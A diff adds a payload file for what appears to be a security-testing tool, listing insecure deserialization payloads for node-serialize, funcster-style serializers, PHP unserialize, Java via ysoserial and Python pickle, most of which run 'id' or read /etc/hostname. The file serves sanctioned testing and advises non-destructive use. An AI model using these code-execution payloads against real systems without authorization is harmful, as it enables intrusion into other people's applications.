@@ -1,0 +1,23 @@
+# Insecure deserialization payloads (send in the body/param the app deserializes).
+# Route through the guarded engine. Deserialization is state-changing by nature: only
+# run a payload that proves the mechanism non-destructively (e.g. read a benign file or
+# echo a string), never drop/delete data.
+
+# --- Node.js: node-serialize (IIFE gadget) ---
+{"rce":"_$$ND_FUNC$$_function(){return 'pwned'}()"}
+{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('id', function(error, stdout, stderr) { console.log(stdout) })}()"}
+{"rce":"_$$ND_FUNC$$_function(){require('fs').readFileSync('/etc/hostname','utf8')}()"}
+
+# --- Node.js: funcster / serialize-javascript style ---
+{"toString":{"$$typeof":"function","body":"return process.mainModule.require('child_process').execSync('id').toString()"}}
+
+# --- PHP unserialize (object injection) ---
+O:8:"stdClass":1:{s:4:"file";s:11:"/etc/hostname";}
+O:8:"stdClass":1:{s:4:"cmd";s:2:"id";}
+a:1:{i:0;O:8:"stdClass":1:{s:4:"file";s:11:"/etc/hostname";}}
+
+# --- Java (run via ysoserial; not a literal payload) ---
+# ysoserial CommonsCollections1 'id'
+
+# --- Python pickle ---
+cos\nsystem\n(S'id'\ntR.
